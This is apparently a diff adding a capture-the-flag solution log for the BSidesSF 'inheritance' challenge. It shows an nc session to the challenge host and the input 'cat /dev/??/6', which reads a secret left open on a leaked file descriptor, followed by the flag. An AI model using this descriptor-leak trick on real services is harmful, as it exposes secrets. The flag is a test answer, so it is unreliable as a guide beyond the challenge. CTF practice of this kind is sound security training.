@@ -1,0 +1,10 @@
+CTF{0_cl03x3c_1s_y0ur_fr13nd_f0r_fd_l34ks}
+
+zenniskayy@ZennisKayy:.../CTF/BSidesSF/inheritance$ nc inheritance-edc25d28.challenges.bsidessf.net 1337
+--- Secure Command Execution Service ---
+[*] Secret configuration securely loaded into memory (FD 6).
+[*] Enter a command to run (max 32 chars): cat /dev/??/6
+cat /dev/??/6
+
+[*] Executing: cat /dev/??/6
+CTF{0_cl03x3c_1s_y0ur_fr13nd_f0r_fd_l34ks}
